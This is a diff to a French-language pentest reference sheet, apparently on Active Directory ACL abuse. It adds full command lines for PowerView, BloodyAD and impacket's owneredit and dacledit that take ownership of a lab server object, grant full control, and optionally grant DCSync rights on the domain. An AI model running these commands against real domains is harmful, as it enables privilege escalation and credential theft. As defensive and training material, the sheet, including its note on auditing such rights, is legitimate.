@@ -33,5 +33,7 @@ sections:
       - "**Parade** : auditer les droits de type WriteOwner / WriteDACL et les retirer ; BloodHound en repère la plupart."
   - titre: Outils
     points:
-      - "PowerView `Set-DomainObjectOwner` puis `Add-DomainObjectAcl -Rights All`"
-      - "`impacket-owner.py` et `impacket-dacledit.py`"
+
+      - "PowerView `Set-DomainObjectOwner -Identity SRV01 -OwnerIdentity utilisateur -Verbose` puis, une fois propriétaire, `Add-DomainObjectAcl -TargetIdentity SRV01 -PrincipalIdentity utilisateur -Rights All -Verbose` ; BloodyAD `add genericAll SRV01 utilisateur`."
+      - "`impacket-owneredit -action write -target 'CN=SRV01,OU=Serveurs,DC=domaine,DC=lab' -new-owner utilisateur domaine.lab/utilisateur:motdepasse@10.0.0.10` puis `impacket-dacledit -action write -target 'CN=SRV01,OU=Serveurs,DC=domaine,DC=lab' -principal utilisateur -rights FullControl domaine.lab/utilisateur:motdepasse@10.0.0.10` (`-rights DCSync` pour viser le domaine)."
+      - "Traçabilité : `impacket-dacledit -action backup -file save.txt …` avant, `-action restore -file save.txt` après ; `-rights-guid` pour un droit précis, `-inheritance` pour la descendance."
